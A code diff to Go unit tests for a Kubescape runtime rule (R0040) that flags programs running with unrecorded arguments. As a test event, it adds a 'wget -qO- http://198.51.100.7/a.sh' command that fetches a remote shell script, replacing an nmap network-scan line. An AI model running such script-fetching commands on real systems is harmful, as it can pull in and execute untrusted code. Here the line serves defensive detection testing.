@@ -18,10 +18,11 @@ import (
 	"github.com/kubescape/rulelibrary/pkg/common"
 )
 
-// recordedExecs is the learned baseline shared by the tests: the binary
-// /usr/bin/curl is allowed, and was observed during learning with exactly one
-// argv vector. R0040 must stay silent when that vector is replayed and fire
-// when /usr/bin/curl is invoked with any other argv.
+// recordedExecs is the learned baseline shared by the tests. Each path was
+// observed during learning with exactly one argv vector: curl, python3.11 and
+// pip3.11 are watched programs, readlink is a profiled program outside the
+// watched set. R0040 must stay silent when a recorded vector is replayed and
+// fire when a watched program runs with any other argv.
 func recordedExecs() []v1beta1.ExecCalls {
 	return []v1beta1.ExecCalls{
 		{Path: "/usr/bin/curl", Args: []string{"/usr/bin/curl", "--fail", "https://api.internal/health"}},
@@ -127,6 +128,12 @@ func TestR0040UniqueIDNormalizesDigits(t *testing.T) {
 	if c := uid([]string{"/bin/sh", "-c", "id"}); c == a {
 		t.Fatalf("different commands must not share a unique id: %q", c)
 	}
+	// Letters are kept: hex IDs that differ only in letters stay distinct.
+	h1 := uid([]string{"/bin/sh", "-c", "rm /tmp/job-deadbeef"})
+	h2 := uid([]string{"/bin/sh", "-c", "rm /tmp/job-cafef00d"})
+	if h1 != "sh_/bin/sh_/bin/sh -c rm /tmp/job-deadbeef" || h1 == h2 {
+		t.Fatalf("letters must be kept in the unique id: %q vs %q", h1, h2)
+	}
 }
 
 func newObjCacheWithProfile() *objectcachev1.RuleObjectCacheMock {
@@ -227,12 +234,12 @@ func TestR0040UnknownPathStaysSilent(t *testing.T) {
 	}
 
 	e := &utils.StructEvent{
-		Args:        []string{"/usr/bin/nmap", "-sS", "10.0.0.0/8"},
-		Comm:        "nmap",
+		Args:        []string{"/usr/bin/wget", "-qO-", "http://198.51.100.7/a.sh"},
+		Comm:        "wget",
 		Container:   "test",
 		ContainerID: "test",
 		EventType:   utils.ExecveEventType,
-		ExePath:     "/usr/bin/nmap",
+		ExePath:     "/usr/bin/wget",
 		Pcomm:       "bash",
 		Pid:         1234,
 	}
@@ -257,7 +264,7 @@ func TestR0040UnknownPathStaysSilent(t *testing.T) {
 		t.Fatalf("Failed to evaluate rule: %v", err)
 	}
 	if triggered {
-		t.Errorf("R0040 must stay silent for an unknown path (/usr/bin/nmap); that case belongs to R0001")
+		t.Errorf("R0040 must stay silent for an unknown path (/usr/bin/wget is watched but not profiled); that case belongs to R0001")
 	}
 }
 
